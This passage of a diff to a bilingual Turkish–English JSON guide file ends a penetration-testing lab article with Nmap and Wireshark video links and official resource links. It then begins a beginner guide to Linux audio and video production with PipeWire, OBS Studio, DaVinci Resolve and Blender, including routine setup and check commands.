+              "tr": "Yazılı adımları görsel olarak takip etmek isterseniz aşağıdaki iki videoyu kullanabilirsiniz. İlk video İngilizce olarak Nmap ile ağ keşfi ve zafiyet taramasını anlatır; ikinci video Türkçe olarak Nmap'i sıfırdan ileri seviyeye, temel komutlarla gösterir. Ek videolarda ise İngilizce Wireshark temelleri ve Türkçe Wireshark kullanımı bulunur.",
+              "en": "Use the two videos below if you want to follow the steps visually. The first covers network discovery and vulnerability scanning with Nmap in English; the second teaches Nmap from scratch to advanced with essential commands in Turkish. The extra videos cover Wireshark basics in English and Wireshark usage in Turkish."
+            }
+          },
+          {
+            "type": "videos",
+            "items": [
+              {
+                "id": "4t4kBkMsDbQ",
+                "url": "https://www.youtube.com/watch?v=4t4kBkMsDbQ",
+                "title": {
+                  "tr": "Nmap Tutorial to find Network Vulnerabilities",
+                  "en": "Nmap Tutorial to find Network Vulnerabilities"
+                },
+                "source": {
+                  "tr": "NetworkChuck (İngilizce)",
+                  "en": "NetworkChuck (English)"
+                },
+                "description": {
+                  "tr": "Nmap ile ağ keşfi, port tarama ve zafiyet bulma adımlarını canlı denemelerle anlatır.",
+                  "en": "Explains network discovery, port scanning, and finding vulnerabilities with Nmap using live examples."
+                }
+              },
+              {
+                "id": "VwiZyKfVVjc",
+                "url": "https://www.youtube.com/watch?v=VwiZyKfVVjc",
+                "title": {
+                  "tr": "Nmap Dersi: 7 Dakikada Sıfırdan İleri Seviye (Tüm Temel Komutlar)",
+                  "en": "Nmap Dersi: 7 Dakikada Sıfırdan İleri Seviye (Tüm Temel Komutlar)"
+                },
+                "source": {
+                  "tr": "Hamza PEKDOĞAN (Wiseman) (Türkçe)",
+                  "en": "Hamza PEKDOĞAN (Wiseman) (Turkish)"
+                },
+                "description": {
+                  "tr": "Nmap'in temel komutlarını ve tarama türlerini Türkçe olarak kısa ve öz biçimde gösterir.",
+                  "en": "Demonstrates the essential Nmap commands and scan types concisely in Turkish."
+                }
+              }
+            ]
+          },
+          {
+            "type": "videos",
+            "items": [
+              {
+                "id": "OU-A2EmVrKQ",
+                "url": "https://www.youtube.com/watch?v=OU-A2EmVrKQ",
+                "title": {
+                  "tr": "Learn Wireshark! Tutorial for BEGINNERS",
+                  "en": "Learn Wireshark! Tutorial for BEGINNERS"
+                },
+                "source": {
+                  "tr": "Chris Greer (İngilizce)",
+                  "en": "Chris Greer (English)"
+                },
+                "description": {
+                  "tr": "Wireshark arayüzünü, yakalama yapmayı ve temel filtreleri profesyonel bir eğitmenle anlatır.",
+                  "en": "Covers the Wireshark interface, capturing traffic, and basic filters with a professional instructor."
+                }
+              },
+              {
+                "id": "P3iH7OVn7IE",
+                "url": "https://www.youtube.com/watch?v=P3iH7OVn7IE",
+                "title": {
+                  "tr": "Wireshark Nedir? Nasıl Kullanılır?",
+                  "en": "Wireshark Nedir? Nasıl Kullanılır?"
+                },
+                "source": {
+                  "tr": "Cemal Taner (Türkçe)",
+                  "en": "Cemal Taner (Turkish)"
+                },
+                "description": {
+                  "tr": "Wireshark'ın ne işe yaradığını ve ağ trafiğini nasıl inceleyeceğinizi Türkçe anlatır.",
+                  "en": "Explains what Wireshark does and how to inspect network traffic in Turkish."
+                }
+              }
+            ],
+            "title": {
+              "tr": "Ek videolar",
+              "en": "Extra videos"
+            },
+            "text": {
+              "tr": "Kali Linux kurulumu ve laboratuvar ağını kendiniz kurmak için önceki bölümlerdeki adımları izleyin; videolardaki taramaları yalnızca kendi laboratuvarınızda tekrar edin.",
+              "en": "Follow the steps in the earlier sections to install Kali Linux and build your lab network yourself; repeat the scans in the videos only in your own lab."
+            }
+          }
+        ]
+      },
+      {
+        "id": "additional-resources",
+        "icon": "link",
+        "title": {
+          "tr": "Ek kaynaklar ve güvenilir bağlantılar",
+          "en": "Additional resources and trusted links"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Nmap, Wireshark, Kali ve sızma testi metodolojisi hakkında en güncel kaynaklara ulaşmak için aşağıdaki sekiz güvenilir bağlantıyı kullanın. Araç sürümleri ve standartlar değiştiği için özellikle resmî belgelere ve NIST/OWASP gibi kurumsal kaynaklara öncelik verin.",
+              "en": "Use the eight trusted links below to reach the most current sources on Nmap, Wireshark, Kali, and penetration testing methodology. Because tool versions and standards change, prioritize official documentation and institutional references such as NIST and OWASP."
+            }
+          },
+          {
+            "type": "links",
+            "items": [
+              {
+                "href": "https://nmap.org/book/man.html",
+                "external": true,
+                "label": "Nmap Reference Guide",
+                "text": {
+                  "tr": "Nmap'in tüm seçenekleri, tarama türleri ve NSE kullanımı için resmî başvuru.",
+                  "en": "Official reference for all Nmap options, scan types, and NSE usage."
+                }
+              },
+              {
+                "href": "https://nmap.org/docs.html",
+                "external": true,
+                "label": "Nmap Documentation",
+                "text": {
+                  "tr": "Nmap kitabı, NSE belgeleri, kullanım örnekleri ve sürüm notları.",
+                  "en": "Nmap book, NSE documentation, usage examples, and release notes."
+                }
+              },
+              {
+                "href": "https://www.wireshark.org/docs/wsug_html_chunked/",
+                "external": true,
+                "label": "Wireshark User's Guide",
+                "text": {
+                  "tr": "Wireshark arayüzü, yakalama, filtreler ve protokol analizi için resmî kılavuz.",
+                  "en": "Official guide to the Wireshark interface, capturing, filters, and protocol analysis."
+                }
+              },
+              {
+                "href": "https://www.kali.org/docs/",
+                "external": true,
+                "label": "Kali Linux Documentation",
+                "text": {
+                  "tr": "Kali kurulumu, araç kullanımı, sanallaştırma ve gizlilik notları.",
+                  "en": "Kali installation, tool usage, virtualization, and privacy notes."
+                }
+              },
+              {
+                "href": "https://docs.metasploit.com/",
+                "external": true,
+                "label": "Metasploit Documentation",
+                "text": {
+                  "tr": "Metasploit modülleri, msfconsole, yükler ve sömürü sonrası araçlar.",
+                  "en": "Metasploit modules, msfconsole, payloads, and post-exploitation tools."
+                }
+              },
+              {
+                "href": "https://csrc.nist.gov/pubs/sp/800/115/final",
+                "external": true,
+                "label": "NIST SP 800-115",
+                "text": {
+                  "tr": "Bilgi güvenliği testi ve değerlendirmesi için resmi metodoloji rehberi.",
+                  "en": "Official methodology guide for information security testing and assessment."
+                }
+              },
+              {
+                "href": "https://owasp.org/www-project-web-security-testing-guide/",
+                "external": true,
+                "label": "OWASP Web Security Testing Guide",
+                "text": {
+                  "tr": "Web uygulamaları için kapsamlı test kontrol listesi ve yöntemler.",
+                  "en": "Comprehensive testing checklist and methods for web applications."
+                }
+              },
+              {
+                "href": "https://attack.mitre.org/",
+                "external": true,
+                "label": "MITRE ATT&CK",
+                "text": {
+                  "tr": "Gerçek saldırı taktikleri, teknikleri ve savunma tespitleri bilgi tabanı.",
+                  "en": "Knowledge base of real-world attack tactics, techniques, and defensive detections."
+                }
+              }
+            ]
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "linux-desktop-audio-video-production",
+    "category": "install-hardware",
+    "order": 8,
+    "icon": "film",
+    "tone": "plum",
+    "published": "2026-12-26",
+    "updated": "2026-12-26",
+    "readingTime": 29,
+    "level": {
+      "tr": "Başlangıç",
+      "en": "Beginner"
+    },
+    "title": {
+      "tr": "Linux Masaüstünde Ses, Video ve Detaylı Üretim: PipeWire, OBS, DaVinci Resolve ve Blender",
+      "en": "Audio, Video, and Detailed Production on the Linux Desktop: PipeWire, OBS, DaVinci Resolve, and Blender"
+    },
+    "summary": {
+      "tr": "Linux'ta başlangıç seviyesinde ses ve video üretimi rehberi: PipeWire ile ses yönetimi, OBS Studio ile ekran kaydı ve yayın, DaVinci Resolve ile kurgu, Blender ile 3D ve görsel efektler, donanım planlaması, üretim akışı, sorun giderme ve kontrol listesi.",
+      "en": "A beginner's guide to audio and video production on Linux: audio management with PipeWire, screen recording and streaming with OBS Studio, editing with DaVinci Resolve, 3D and visual effects with Blender, hardware planning, production workflow, troubleshooting, and a checklist."
+    },
+    "highlights": {
+      "tr": [
+        "PipeWire'nin ses altyapısını ve wpctl, pw-top, qpwgraph araçlarını sade bir dille anlatan giriş",
+        "OBS Studio, DaVinci Resolve ve Blender'ın güvenli kurulumu ve ilk ayarları",
+        "Ekran kaydından kurguya, podcast'ten 3D render'a uzanan gerçek bir üretim akışı",
+        "Ses, ekran yakalama, GPU sürücüsü ve performans sorunları için pratik çözümler"
+      ],
+      "en": [
+        "A plain-language introduction to PipeWire's audio stack and the wpctl, pw-top, and qpwgraph tools",
+        "Safe installation and first settings for OBS Studio, DaVinci Resolve, and Blender",
+        "A real production workflow from screen recording to editing, podcasts to 3D renders",
+        "Practical fixes for audio, screen capture, GPU driver, and performance problems"
+      ]
+    },
+    "tags": {
+      "tr": [
+        "Linux",
+        "Ses",
+        "Video",
+        "PipeWire",
+        "OBS Studio",
+        "DaVinci Resolve",
+        "Blender",
+        "Üretim"
+      ],
+      "en": [
+        "Linux",
+        "Audio",
+        "Video",
+        "PipeWire",
+        "OBS Studio",
+        "DaVinci Resolve",
+        "Blender",
+        "Production"
+      ]
+    },
+    "sections": [
+      {
+        "id": "overview",
+        "icon": "film",
+        "title": {
+          "tr": "Genel bakış: Linux'ta üretim aracı seçmek ve donanım planlamak",
+          "en": "Overview: choosing production tools and planning hardware on Linux"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Linux masaüstünde bugün podcast kaydından ekran videosuna, renk düzenlemeden 3D animasyona kadar ciddi üretim yapmak mümkündür. Bu rehberdeki dört araç birbirini tamamlar: PipeWire ses aygıtlarını, yazılım mikserini ve uygulamalar arası ses yönlendirmesini yönetir; OBS Studio ekran, kamera ve mikrofon kaydı alıp canlı yayın yapabilir; DaVinci Resolve profesyonel video kurgusu, renk ve ses işleme sunar; Blender ise 3D modelleme, animasyon, görsel efekt ve video kurgu (Video Sequencer) yetenekleri sağlar. Önce hangi işi yapmak istediğinizi netleştirin; hepsini aynı gün kurmak zorunda değilsiniz.",
+              "en": "Serious production is possible on the Linux desktop today, from podcast recording to screen videos, colour grading to 3D animation. The four tools in this guide complement each other: PipeWire manages audio devices, the software mixer, and sound routing between applications; OBS Studio records the screen, camera, and microphone and can stream live; DaVinci Resolve offers professional video editing, colour, and audio processing; Blender provides 3D modelling, animation, visual effects, and a video sequencer. First clarify what you want to make; you do not have to install everything on day one."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Araç",
+                "Ne için?",
+                "Kimler için?",
+                "Zorluk"
+              ],
+              "en": [
+                "Tool",
+                "Best for",
+                "Who it is for",
+                "Difficulty"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "PipeWire",
+                  "Ses aygıtları, düşük gecikmeli yol, ekran paylaşımı ve uygulama yönlendirmesi.",
+                  "Tüm Linux masaüstü kullanıcıları; ek kurulum gerekmez.",
+                  "Başlangıç (mevcut sistemde hazır)."
+                ],
+                [
+                  "OBS Studio",
+                  "Ekran kaydı, kamera, mikrofon, canlı yayın, sanal kamera.",
+                  "Öğretici video, yayın, toplantı kaydı yapanlar.",
+                  "Başlangıç."
+                ],
+                [
+                  "DaVinci Resolve",
+                  "Çok kanallı kurgu, renk düzeltme, ses miks, görsel efekt.",
+                  "Video editörleri, içerik üreticileri.",
+                  "Orta (donanım ister)."
+                ],
+                [
+                  "Blender",
+                  "3D modelleme, animasyon, render, kompozit ve video kurgu.",
+                  "3D sanatçıları, animatörler, VFX meraklıları.",
+                  "Başlangıçtan ileri seviyeye."
+                ]
+              ],
+              "en": [
+                [
+                  "PipeWire",
+                  "Audio devices, low-latency routing, screen sharing, and app routing.",
+                  "All Linux desktop users; no extra install needed.",
+                  "Beginner (already present on modern systems)."
+                ],
+                [
+                  "OBS Studio",
+                  "Screen recording, camera, microphone, live streaming, virtual camera.",
+                  "Tutorial creators, streamers, meeting recorders.",
+                  "Beginner."
+                ],
+                [
+                  "DaVinci Resolve",
+                  "Multi-track editing, colour correction, audio mixing, visual effects.",
+                  "Video editors and content creators.",
+                  "Intermediate (needs capable hardware)."
+                ],
+                [
+                  "Blender",
+                  "3D modelling, animation, rendering, compositing, and video editing.",
+                  "3D artists, animators, VFX enthusiasts.",
+                  "Beginner to advanced."
+                ]
+              ]
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Donanım planlaması çoğu sorunun önüne geçer. Video kurgu ve 3D render işlemci, bellek, GPU ve depolama hızına birlikte yüklenir: 1080p kurgu için 16 GB RAM ile başlanabilirken 4K çok kanallı işlerde 32 GB ve üzeri rahat çalışma alanı sağlar. Proje dosyaları, önbellekler (cache) ve vekil medya (proxy) için ayrı bir NVMe SSD büyük kolaylıktır. GPU tarafında NVIDIA'nın kapalı kaynak sürücüsü CUDA/OptiX desteğiyle DaVinci Resolve ve Blender için en sorunsuz seçenektir; AMD kartlarda ROCm/HIP ve OpenCL desteği sürüm ve dağıtıma göre değişir. Bu konuda takılırsanız donanım sürücüleri rehberine bakın.",
+              "en": "Hardware planning prevents most problems. Video editing and 3D rendering load the CPU, memory, GPU, and storage at once: 16 GB RAM is a workable start for 1080p editing while 32 GB or more gives comfortable headroom for multi-track 4K work. A separate NVMe SSD for project files, caches, and proxy media is a big convenience. On the GPU side NVIDIA's proprietary driver is the most trouble-free option for DaVinci Resolve and Blender thanks to CUDA/OptiX support; on AMD cards ROCm/HIP and OpenCL support varies by version and distribution. If you get stuck here, see the hardware drivers guide."
+            }
+          },
+          {
+            "type": "callout",
+            "tone": "tip",
+            "title": {
+              "tr": "Önce tek bir araçla küçük bir proje bitirin",
+              "en": "Finish one small project with one tool first"
+            },
+            "text": {
+              "tr": "Dört aracı aynı anda öğrenmeye çalışmak bunaltıcı olabilir. Örneğin ilk gün OBS ile 60 saniyelik bir ekran kaydı alın, ikinci gün bu kaydı DaVinci Resolve'da kesip başlık ekleyin, üçüncü gün Blender'da dönen bir küp render edip kurguya ekleyin. Küçük bitmiş projeler, aracın mantığını en hızlı öğreten yoldur.",
+              "en": "Trying to learn all four tools at once can be overwhelming. For example: on day one record a 60-second screen clip with OBS, on day two cut it in DaVinci Resolve and add a title, on day three render a spinning cube in Blender and add it to the edit. Small finished projects teach a tool's logic fastest."
+            }
+          }
+        ]
+      },
+      {
+        "id": "pipewire",
+        "icon": "music",
+        "title": {
+          "tr": "PipeWire: ses aygıtları, düşük gecikme ve uygulama yönlendirmesi",
+          "en": "PipeWire: audio devices, low latency, and application routing"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Modern Linux masaüstlerinde ses ve ekran paylaşımı altyapısı PipeWire'dır. PipeWire, ALSA aygıtlarını ve uygulamaları tek bir grafikte birleştirir; eski PulseAudio uygulamalarıyla uyumludur ve JACK gibi profesyonel ses uygulamalarına düşük gecikmeli erişim sağlar. Yanında oturum yöneticisi WirePlumber aygıtları ve profilleri yönetir. Güncel Ubuntu, Fedora, Debian, Arch ve Linux Mint sürümlerinde PipeWire genellikle varsayılan olarak kuruludur; önce mevcut durumu kontrol edin, gereksiz yere PulseAudio ile değiştirmeyin.",
+              "en": "On modern Linux desktops the infrastructure for audio and screen sharing is PipeWire. PipeWire unites ALSA devices and applications in a single graph; it is compatible with legacy PulseAudio applications and provides low-latency access to professional audio applications such as JACK. The session manager WirePlumber manages devices and profiles alongside it. PipeWire is usually installed by default on current Ubuntu, Fedora, Debian, Arch, and Linux Mint releases; check the current state first and do not replace it with PulseAudio unnecessarily."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "PipeWire durumunu kontrol etme ve temel araçlar",
+              "en": "Checking PipeWire status and basic tools"
+            },
+            "text": "# Is PipeWire running for the current user?\nsystemctl --user status pipewire wireplumber pipewire-pulse --no-pager | head -30\n\n# List output devices, input devices, and active streams\nwpctl status\nwpctl get-volume @DEFAULT_AUDIO_SINK@\n\n# Set the default volume to 60% and unmute the current sink\nwpctl set-volume @DEFAULT_AUDIO_SINK@ 0.60\nwpctl set-mute @DEFAULT_AUDIO_SINK@ 0\n\n# Real-time graph and CPU/latency overview (press q to quit)\npw-top\n\n# Old PulseAudio-compatible clients still work\npactl info | head -12\npactl list sinks short\n\n# Graphical patch bay for routing apps to devices (install package qpwgraph)\nqpwgraph &\n\n# Userspace audio logs when something is silent or crackling\njournalctl --user -u pipewire -u wireplumber -n 60 --no-pager",
+            "note": {
+              "tr": "Bir uygulamanın sesi duyulmuyorsa önce wpctl status çıktısında doğru çıkış aygıtının varsayılan (⭐ işaretli) olduğundan emin olun. OBS ve DaVinci Resolve gibi uygulamalar ses aygıtını kendi ayarlarından seçebilir; sistem varsayılanı değişse bile uygulama farklı bir aygıtı seçili tutuyor olabilir.",
+              "en": "If an application is silent, first check in wpctl status that the right output device is the default (marked with a star). Applications such as OBS and DaVinci Resolve can select their own audio devices; even if the system default changes, the app may still be using a different device."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Kayıt ve canlı yayın için genellikle 48 kHz örnekleme oranı ve 1024 örnek (buffer) dengeli bir başlangıçtır; düşük gecikme isteyen MIDI/enstrüman işlerinde 256 veya 128 örnek deneyebilirsiniz. Ayarları ~/.config/pipewire/pipewire.conf.d/ altına küçük bir dosya ekleyerek kişiselleştirebilirsiniz. Mikrofonda gürültü azaltma veya kapı (gate) gibi efektler için OBS'nin ses filtreleri (Noise Suppression, Noise Gate, Compressor) başlangıç için yeterlidir; daha ileri işler için EasyEffects veya PipeWire filter-chain kullanılabilir. Bluetooth kulaklıklarda A2DP (yüksek kalite, yüksek gecikme) ve HSP/HFP (mikrofonlu, düşük kalite) profilleri arasında seçim yapmanız gerekebilir.",
+              "en": "For recording and live streaming, a 48 kHz sample rate and a 1024-sample buffer are a balanced starting point; for low-latency MIDI/instrument work you can try 256 or 128 samples. You can customise settings by adding a small file under ~/.config/pipewire/pipewire.conf.d/. For effects such as noise reduction or a gate on the microphone, OBS's audio filters (Noise Suppression, Noise Gate, Compressor) are enough to start; EasyEffects or PipeWire filter-chain can be used for more advanced work. On Bluetooth headphones you may need to choose between A2DP (high quality, higher latency) and HSP/HFP (with microphone, lower quality) profiles."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "PipeWire örnekleme oranı ve gecikme ayarı (isteğe bağlı)",
+              "en": "PipeWire sample rate and latency configuration (optional)"
+            },
+            "text": "# Create a user configuration snippet (applies on next login or restart)\nmkdir -p ~/.config/pipewire/pipewire.conf.d\ncat > ~/.config/pipewire/pipewire.conf.d/99-recording.conf <<'EOF'\n# 48 kHz is the standard rate for video and streaming work\ncontext.properties = {\n    default.clock.rate          = 48000\n    default.clock.allowed-rates = [ 48000 44100 ]\n    default.clock.quantum       = 1024\n    default.clock.min-quantum   = 256\n    default.clock.max-quantum   = 2048\n}\nEOF\n\n# Restart the user audio services and verify the new rate\nsystemctl --user restart pipewire wireplumber pipewire-pulse\npactl info | grep -E 'Default Sink|Sample Specification'\nwpctl status | head -20",
+            "note": {
+              "tr": "Bu ayar tüm sistem için geçerlidir; sorun çıkarsa dosyayı silip servisleri yeniden başlatmanız yeterlidir. Canlı enstrüman çalmıyorsanız çok düşük quantum değerleri kullanmayın; xrun (kesinti) ve çıtırtı riski artar.",
+              "en": "This setting affects the whole system; if problems appear, delete the file and restart the services. Do not use very low quantum values unless you play live instruments; the risk of xruns (dropouts) and crackles increases."
+            }
+          }
+        ]
+      },
+      {
+        "id": "obs-studio",
+        "icon": "film",
+        "title": {
+          "tr": "OBS Studio: ekran kaydı, kamera, mikrofon ve canlı yayın",
+          "en": "OBS Studio: screen recording, camera, microphone, and live streaming"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "OBS Studio açık kaynaklı ekran kaydı ve canlı yayın yazılımıdır. Linux'ta Flatpak (Flathub üzerinden com.obsproject.Studio) veya dağıtımınızın paketiyle kurulabilir. Flatpak sürümü güncel ve güvenli sandbox içinde çalışır; ancak ekran yakalama için PipeWire portal izinlerini ilk kullanımda onaylamanız gerekir. Kayıt ayarlarında önce çözünürlük ve kare hızını (örneğin 1080p 30 veya 60 fps), ardından kodlayıcıyı seçin: CPU için x264, NVIDIA için NVENC, AMD için VAAPI/AMF, Intel için Quick Sync. Kayıtları MKV olarak alıp işiniz bitince MP4'e dönüştürmek, çökme durumunda dosyanın bozulmasını önler.",
+              "en": "OBS Studio is an open-source screen recording and live streaming application. On Linux install it as a Flatpak (com.obsproject.Studio on Flathub) or from your distribution's package. The Flatpak version is current and runs in a secure sandbox; however you must approve the PipeWire portal permission for screen capture on first use. In recording settings choose resolution and frame rate first (for example 1080p at 30 or 60 fps), then the encoder: x264 for CPU, NVENC for NVIDIA, VAAPI/AMF for AMD, Quick Sync for Intel. Recording as MKV and converting to MP4 when finished prevents a corrupt file if OBS crashes."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "OBS Studio kurulumu ve kayıt dosyasını onarma",
+              "en": "Installing OBS Studio and repairing a recording file"
+            },
+            "text": "# Flatpak installation (recommended on most desktops)\nflatpak install -y flathub com.obsproject.Studio\nflatpak run com.obsproject.Studio\n\n# Check Flatpak permissions if screen capture or microphone is blocked\nflatpak permissions com.obsproject.Studio\n# Allow Wayland screen capture through the portal when OBS asks\n\n# Record in MKV, then convert to MP4 without re-encoding\n# (OBS can also remux from File -> Remux Recordings)\nffmpeg -i recording.mkv -c copy recording.mp4\n\n# If a recording was interrupted, try repairing the MKV container\nffmpeg -i broken.mkv -c copy repaired.mkv\n\n# Check available hardware encoders with FFmpeg\nffmpeg -hide_banner -encoders 2>/dev/null | grep -E 'nvenc|vaapi|qsv|amf' | head -15\n\n# Inspect whether the GPU encoder is actually used\nnvidia-smi 2>/dev/null | head -15 || true\nvainfo 2>/dev/null | head -15 || true",
+            "note": {
+              "tr": "Kayıt sırasında kare düşüyorsa (dropped frames) çözünürlüğü veya fps'i düşürün, kodlayıcıyı değiştirin ya da ekran kaynağını pencere bazlı yakalayın. Yayın yapacaksanız internet hızınıza göre bitrate seçin; test yayını yapmadan doğrudan canlıya çıkmayın.",
+              "en": "If frames drop during recording, lower the resolution or fps, change the encoder, or capture a single window instead of the whole screen. If you plan to stream, choose a bitrate that fits your upload speed; do not go live without a test stream."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "OBS'de sahneler (Scenes) ve kaynaklar (Sources) mantığını öğrenmek işinizi çok kolaylaştırır: 'Kayıt' sahnesinde ekran ve mikrofon, 'Kamera' sahnesinde webcam ve mikrofon, 'Bekleme' sahnesinde bir görsel ve sayaç olabilir. Sources menüsünden Display Capture (Wayland'de PipeWire portal), Window Capture, Video Capture Device (kamera), Audio Output Capture (sistem sesi) ve Audio Input Capture (mikrofon) ekleyebilirsiniz. Her mikrofon kaynağına sağ tıklayıp Filters → Noise Suppression (RNNoise) ve Noise Gate eklemek arka plan gürültüsünü ciddi biçimde azaltır. Sanal kamera özelliği OBS görüntüsünü Zoom, Discord veya tarayıcı gibi uygulamalara kamera olarak sunar.",
+              "en": "Understanding Scenes and Sources in OBS makes your work much easier: a 'Recording' scene can hold the screen and microphone, a 'Camera' scene the webcam and microphone, and a 'Standby' scene an image and a countdown. From the Sources menu you can add Display Capture (PipeWire portal on Wayland), Window Capture, Video Capture Device (camera), Audio Output Capture (system audio), and Audio Input Capture (microphone). Right-clicking a microphone source and adding Filters → Noise Suppression (RNNoise) and Noise Gate greatly reduces background noise. The virtual camera feature presents the OBS output as a camera to applications such as Zoom, Discord, or a browser."
+            }
+          }
+        ]
+      },
+      {
+        "id": "davinci-resolve",
+        "icon": "monitor",
+        "title": {
+          "tr": "DaVinci Resolve: kurulum, GPU gereksinimleri ve ilk kurgu",
+          "en": "DaVinci Resolve: installation, GPU requirements, and first edit"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "DaVinci Resolve, ücretsiz sürümüyle bile çok kanallı kurgu, renk düzeltme, Fairlight ses mikseri ve Fusion görsel efektleri sunan profesyonel bir stüdyo yazılımıdır. Linux'ta resmî kurulum paketi Blackmagic Design'ın indirme sayfasından gelir; kurulum öncesinde grafik sürücünüzün doğru kurulu olduğundan emin olun (NVIDIA için kapalı kaynak sürücü, AMD için ROCm/OpenCL destekli sürücü). Bazı dağıtımlarda libfuse2, libxcb ve ses kütüphaneleri gibi ek paketler gerekir. Kurulumdan sonra ilk açılışta Proje Ayarları'ndan çözünürlük, kare hızı ve renk bilimini (Rec.709 gibi) projenize uygun seçin.",
+              "en": "DaVinci Resolve is a professional studio application that even in its free version offers multi-track editing, colour correction, the Fairlight audio mixer, and Fusion visual effects. On Linux the official installer comes from Blackmagic Design's download page; before installing make sure your graphics driver is correctly installed (proprietary driver for NVIDIA, ROCm/OpenCL-capable driver for AMD). Some distributions need extra packages such as libfuse2, libxcb, and audio libraries. After installation, on first launch set resolution, frame rate, and colour science (such as Rec.709) for your project in Project Settings."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "DaVinci Resolve kurulumu ve sistem kontrolleri",
+              "en": "DaVinci Resolve installation and system checks"
+            },
+            "text": "# 1) Verify that the GPU driver and OpenCL/CUDA stack are visible\nlspci -nnk | grep -A3 -Ei 'vga|3d'\nnvidia-smi 2>/dev/null | head -15 || echo \"No NVIDIA driver detected\"\nclinfo 2>/dev/null | grep -E 'Platform Name|Device Name' | head -10 || true\nglxinfo -B 2>/dev/null | grep -Ei 'renderer|OpenGL version' || true\n\n# 2) Install common runtime dependencies on Debian/Ubuntu\nsudo apt update\nsudo apt install -y libfuse2 libxcb-compat3.1-0 libxcb-cursor0 libxcb-xinerama0   libxcb-icccm4 libxcb-image0 libxcb-keysyms1 libxcb-render-util0 libxcb-shape0   libgl1 libglu1-mesa libasound2t64 2>/dev/null || true\n\n# 3) Download the official Linux installer from Blackmagic Design, then run it\n#    (replace the filename with the version you downloaded)\nchmod +x DaVinci_Resolve_*_Linux.run\n./DaVinci_Resolve_*_Linux.run\n# Follow the graphical installer; install the \"DaVinci Resolve\" package for your user\n\n# 4) After installation, launch from the application menu or:\n#    /opt/resolve/bin/resolve\n\n# 5) If it fails to start, inspect the log and service messages\n#    ~/.local/share/DaVinciResolve/logs/ResolveDebug.txt\n#    journalctl --user -n 80 --no-pager",
+            "note": {
+              "tr": "Paket adları Ubuntu 24.04 ve Debian 13 sürümlerine göre değişebilir; apt install hata verirse eksik paketi atlayıp Resolve'u başlatmayı deneyin. Resmî sürüm indirme sayfasından alınmalıdır; üçüncü taraf sitelerden indirilen paketleri kullanmayın. Donanımınız desteklenmiyorsa alternatif olarak Kdenlive veya Shotcut gibi açık kaynak kurgu araçlarına bakabilirsiniz.",
+              "en": "Package names can differ between Ubuntu 24.04 and Debian 13; if apt install fails, skip the missing package and try starting Resolve. Download only from the official page; do not use packages from third-party sites. If your hardware is unsupported, open-source editors such as Kdenlive or Shotcut are alternatives."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Resolve'da çalışmaya başlamadan önce Proje Ayarları'ndan 'Optimized Media' ve 'Proxy Media' seçeneklerini öğrenmek, 4K klipleri eski veya orta seviye donanımda akıcı düzenlemenin yoludur. Medya havuzuna klipleri sürükleyip zaman çizelgesine ekleyin; Inspector panelinden hız, dönüşüm, kırpma ve ses seviyesi ayarlarını yapın. Renk sayfası temel düzeltmeler için (beyaz dengesi, pozlama, kontrast, doygunluk) yeterlidir. İhracat (Deliver) aşamasında H.264/MP4 yaygın paylaşım için uygundur, ancak Linux sürümünde bazı kodçek/don codec desteği sürüme ve GPU'ya göre değişebileceği için ilk videonuzu kısa bir test klibiyle deneyin. Projeleri düzenli olarak dışa aktarın (Export Project) ve yedekleyin.",
+              "en": "Before starting work in Resolve, learning 'Optimized Media' and 'Proxy Media' in Project Settings is the way to edit 4K clips smoothly on older or mid-range hardware. Drag clips into the media pool and add them to the timeline; use the Inspector for speed, transform, crop, and audio level. The Color page covers basic corrections (white balance, exposure, contrast, saturation). For export (Deliver), H.264/MP4 is suitable for common sharing, but some codec support on Linux varies by version and GPU, so try your first video with a short test clip. Export your projects regularly (Export Project) and back them up."
+            }
+          }
+        ]
+      },
+      {
+        "id": "blender",
+        "icon": "box",
+        "title": {
+          "tr": "Blender: 3D modelleme, animasyon ve render'a giriş",
+          "en": "Blender: getting started with 3D modelling, animation, and rendering"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Blender açık kaynaklı 3D yaratım paketidir; modelleme, heykel, dokulama, animasyon, rigging, simülasyon, render, compositing ve video kurgu (Video Sequencer) araçlarını tek uygulamada toplar. Linux'ta Flatpak (flathub org.blender.Blender), dağıtım paketi, Steam veya resmî tar.gz arşiviyle kurulabilir. Başlangıç için Flatpak veya dağıtım paketi en kolayıdır; birden fazla sürüm denemek isterseniz Steam veya resmî arşivle yan yana sürüm kurabilirsiniz. Blender'ın çalışması için güçlü bir GPU şart değildir; ancak render süresi ve viewport akıcılığı doğrudan donanıma bağlıdır.",
+              "en": "Blender is an open-source 3D creation suite that brings modelling, sculpting, texturing, animation, rigging, simulation, rendering, compositing, and video editing (Video Sequencer) into one application. On Linux it can be installed via Flatpak (flathub org.blender.Blender), distribution package, Steam, or the official tar.gz archive. Flatpak or the distribution package is easiest to start with; if you want to test multiple versions, Steam or the official archive lets you keep versions side by side. A powerful GPU is not mandatory to run Blender, but render time and viewport smoothness depend directly on hardware."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Blender kurulumu ve komut satırı kontrolleri",
+              "en": "Installing Blender and command-line checks"
+            },
